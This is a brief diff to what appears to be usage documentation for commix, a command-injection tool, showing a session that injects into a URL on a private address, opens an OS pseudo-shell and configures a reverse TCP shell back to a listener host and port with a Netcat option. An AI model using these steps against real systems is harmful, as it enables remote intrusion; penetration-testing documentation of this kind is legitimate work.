@@ -24,8 +24,10 @@ root@kali:~/commix# python commix.py --url="http://192.168.178.4/cmd/normal.php?
 [...]
 Pseudo-Terminal (type '?' for available options)
 commix(os_shell) > reverse_tcp
-commix(reverse_tcp_lhost) > 192.168.178.3
-commix(reverse_tcp_lport) > 1234
+commix(reverse_tcp) > set LHOST 192.168.178.3
+LHOST => 192.168.178.3
+commix(reverse_tcp) > set LPORT 1234
+LPORT => 1234
    
   ---[ Reverse TCP shells ]---     
   Type '1' to use a Netcat reverse TCP shell.
